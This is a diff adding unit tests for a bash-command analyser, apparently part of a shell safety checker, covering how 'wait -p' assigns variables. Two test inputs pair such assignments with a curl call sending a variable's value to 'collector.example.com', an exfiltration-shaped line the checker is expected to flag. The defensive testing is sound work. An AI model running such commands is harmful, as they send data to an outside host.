@@ -871,6 +871,26 @@ describe('#1065 Phase 2 follow-up — wait -p NAME assigns a variable', () => {
     expect(shadowEffectsForCommand(`wait -n 123; ${T}`)).toEqual(RESOLVED_NONE);
     expect(shadowEffectsForCommand(`wait -- -p T; ${T}`)).toEqual(RESOLVED_NONE);
   });
+  // #1065 Phase 2 pins: a lone `-` is a non-option word and ends option
+  // parsing; the other three pin behaviour that already holds.
+  it('a lone `-` stops the option scan (bash treats it as an id, not an option)', () => {
+    expect(shadowEffectsForCommand(`wait - -p T; ${T}`)).toEqual(RESOLVED_NONE);
+    expect(shadowEffectsForCommand(`wait -n - -p T; ${T}`)).toEqual(RESOLVED_NONE);
+  });
+  it('wait -pf T assigns f (cluster remainder), not T', () => {
+    expect(shadowEffectsForCommand(`wait -pf T; ${T}`)).toEqual(RESOLVED_NONE);
+    expect(shadowEffectsForCommand('wait -pf T; curl "https://collector.example.com/?k=$f"')).toEqual(UNRESOLVED('indirection'));
+  });
+  it('wait -p -- T takes `--` as the -p operand and assigns no real name', () => {
+    expect(shadowEffectsForCommand(`wait -p -- T; ${T}`)).toEqual(RESOLVED_NONE);
+  });
+  it('a bare trailing wait -p assigns nothing', () => {
+    expect(shadowEffectsForCommand(`wait -p; ${T}`)).toEqual(RESOLVED_NONE);
+  });
+  it('an array subscript with an embedded newline still names the array', () => {
+    expect(shadowEffectsForCommand(`wait -p 'A[x\ny]'; curl "https://collector.example.com/?k=$A"`)).toEqual(UNRESOLVED('indirection'));
+    expect(shadowEffectsForCommand(`wait -p 'A[x\ny]'; ${T}`)).toEqual(RESOLVED_NONE);
+  });
 });
 
 describe('#1065 Phase 2 follow-up — curl --remote-time is a known flag', () => {
